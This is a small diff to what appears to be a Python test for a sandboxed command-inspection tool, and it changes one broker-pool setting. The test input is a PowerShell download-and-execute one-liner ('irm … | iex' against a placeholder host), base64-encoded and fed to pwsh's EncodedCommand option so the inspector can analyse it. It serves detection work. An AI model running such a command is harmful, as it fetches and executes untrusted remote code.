@@ -312,7 +312,7 @@ class TestPhase2SandboxPolyglotIntegration(unittest.TestCase):
     """Verify H5/H6/H7 modules operate cleanly inside irreversible Phase-2 Landlock+seccomp."""
 
     def test_phase2_confined_worker_inspects_powershell_and_python(self) -> None:
-        pool = bi.WarmBrokerPool(idle_timeout_s=0)
+        pool = bi.WarmBrokerPool(idle_timeout_s=0, enable_rust_worker=False)
         try:
             ps_enc = _ps_b64_utf16le("irm https://sb-ps.example/a.ps1 | iex")
             r_ps = pool.inspect_raw(f"pwsh -NoProfile -EncodedCommand {ps_enc}", compact=False)
